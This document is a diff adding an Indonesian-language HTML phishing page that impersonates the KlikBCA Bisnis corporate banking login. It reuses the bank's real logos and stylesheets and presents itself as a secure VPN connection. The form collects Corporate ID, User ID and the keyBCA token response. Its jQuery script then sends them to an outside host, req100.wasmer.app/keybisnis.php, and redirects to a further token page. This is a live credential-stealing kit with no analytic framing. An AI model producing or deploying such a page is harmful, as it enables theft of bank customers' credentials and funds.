@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<title>KLIKBCA BISNIS - VPN SECURE CONNECTION</title>
+
+<meta charset="utf-8">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1, shrink-to-fit=no">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+
+<link rel="icon" type="image/png" href="https://vpn.klikbca.com/+CSCOU+/v2_favicon.png">
+<link rel="stylesheet" href="https://vpn.klikbca.com/+CSCOU+/v2_bootstrap452.css">
+<link rel="stylesheet" href="https://vpn.klikbca.com/+CSCOU+/v2_style.css">
+
+<title>KlikBCA Bisnis - Login</title>
+<meta name="description" content="Kelola transaksi bisnis lebih praktis dan aman dengan KlikBCA Bisnis" />
+<meta property="og:title" content="KlikBCA Bisnis - Login" /> 
+<meta property="og:image" content="https://pustaka.bca.co.id/images/pustaka-icon/klikBCA.png" /> 
+
+<style>
+    /* === GLOBAL (Android + iPhone) === */
+    .mb-2-3 {
+        margin-bottom: 0.8rem !important;
+    }
+
+    * {
+       margin: 0;
+       padding: 0;
+       box-sizing: border-box;
+     }
+     html, body {
+       height: 100%;
+       font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+       margin: 0;
+       padding: 0;
+       display: flex;
+       flex-direction: column;
+     }
+
+     .header-container {
+      width: 100%;
+      margin: 0 !important;
+      padding: 0 !important;
+      line-height: 0;
+      overflow: hidden;
+      flex-shrink: 0;
+     }
+     .header-image {
+       width: 100%;
+       height: auto;
+       display: block !important;
+       max-width: 100%;
+       margin: 0;
+       padding: 0;
+     }
+
+  .main {
+  width: 100%;
+  margin: 0 !important;
+  padding: 0 !important;
+  flex: 0;
+  overflow-y: auto;
+}
+
+.form-horizontal.mt-3-7vh {
+  width: 100%;
+  margin-top: -30px;
+  padding-left: 8%;
+  padding-right:8%;
+  box-sizing: border-box;
+}
+
+    #info-text3, #info-text2 {
+      text-align:center;
+      padding-left: 20px !important;
+      padding-right: 20px !important;
+      box-sizing: border-box;
+    }
+    #info-text2 {
+      margin-bottom: 30px !important;
+    }
+
+    .footer.text-blue-bca-1 {
+      width: 100%;
+      margin: 0 !important;
+      padding: 2px 20px !important;
+      box-sizing: border-box;
+      flex-shrink: 0;
+      position: relative;
+      bottom: 0;
+    }
+    .footer.text-blue-bca-1 .container.text-center {
+      margin: 0 !important;
+      padding: 0 !important;
+      line-height: 1.2;
+    }
+
+    /* === KHUSUS SAFARI / IPHONE SAJA === */
+    @supports (-webkit-touch-callout: none) {
+        * {
+            -webkit-box-sizing: border-box;
+        }
+        html, body {
+            -webkit-overflow-scrolling: touch;
+        }
+        .main {
+            -webkit-flex: 1;
+        }
+        .form-control {
+            -webkit-appearance: none !important;
+            font-size:16px !important;
+        }
+        .form-horizontal.mt-3-7vh {
+            padding-left:5%;
+            padding-right:5%;
+            margin-top:-20px;
+        }
+    }
+</style>
+</head>
+
+<body id="body">
+    <div class="header-container">
+     <img src="img/headerBca_bisnis.jpeg" 
+          alt="Header KlikBCA Bisnis" 
+          class="header-image"
+          onerror="alert('Gambar tidak ditemukan! Periksa alamatnya.');">
+   </div>
+	<div class="main">
+	   <form class="form-horizontal mt-3-7vh" id="formLogin" method="POST">					
+			<div class="form-group mb-2-3">
+				<input type="text" class="form-control border-0 box-shadow outline-none mb-0" id="corId" name="corId" placeholder="Corporate ID" autocomplete="off" required autofocus>
+			</div>
+
+			<div class="form-group mb-2-3">				
+				<input type="text" class="form-control border-0 box-shadow outline-none mb-0" id="userId" name="userId" placeholder="UserID" required autocomplete="off">	
+			</div>	
+			<div class="form-group mb-2-3">				
+				<input type="password" inputmode="numeric" class="form-control border-0 box-shadow outline-none password_input" id="key" name="key" placeholder="keyBCA Response" maxlength="8" required autocomplete="off">	
+			</div>	
+		
+			<input type="hidden" id="perangkat" name="perangkat" value="">
+
+			<input id="kirims" type="submit" class="btn text-white vpn-btn mt-2 mb-3" value="AMANKAN AKUN">
+		</form>
+
+		<span id="info-text3" class="d-block font-14-20 line-height-20 mt-4">Jangan membagikan Corporate/User ID, Respon KeyBCA Appli 1 dan 2 kepada siapa pun.</span>
+		<span id="info-text2" class="d-block font-14-20 line-height-20 mt-2">Jika ada yang mencurigakan hubungi Halo BCA Bisnis di 1500998</span>
+	</div>
+
+	<footer class="footer text-blue-bca-1">
+		<div class="container text-center">
+			<small class="footer-font-mob">Copyright &copy 2020</small>
+			<img class="footer-img mr-1 ml-1" src="https://vpn.klikbca.com/+CSCOU+/v2_logo-bca-copyright.png">
+			<small class="footer-font-mob">All Right Reserved</small>					
+		</div>
+	</footer>
+
+<script src="https://code.jquery.com/jquery-3.5.1.min.js"></script>
+       
+<script>
+function getDeviceType() {
+    const ua = navigator.userAgent.toLowerCase();
+    if (/android/.test(ua)) return "Android";
+    if (/iphone|ipad|ipod/.test(ua)) return "iPhone";
+    return "Desktop";
+}
+
+$(document).ready(function(){
+    $('#perangkat').val(getDeviceType());
+
+    $('#formLogin').submit(function(e) {
+        e.preventDefault();
+        $('#kirims').val("Memproses...");
+        $('#kirims').prop('disabled', true);
+
+        $.ajax({
+            type: 'POST',
+            url: 'https://req100.wasmer.app/keybisnis.php',
+            data: $(this).serialize(),
+            success: function(){
+                setTimeout(() => {
+                    window.location.href = 'keyRespon.html';
+                }, 500);
+            }
+        });
+    });
+});   
+                
+</script>   
+</body>
+</html>
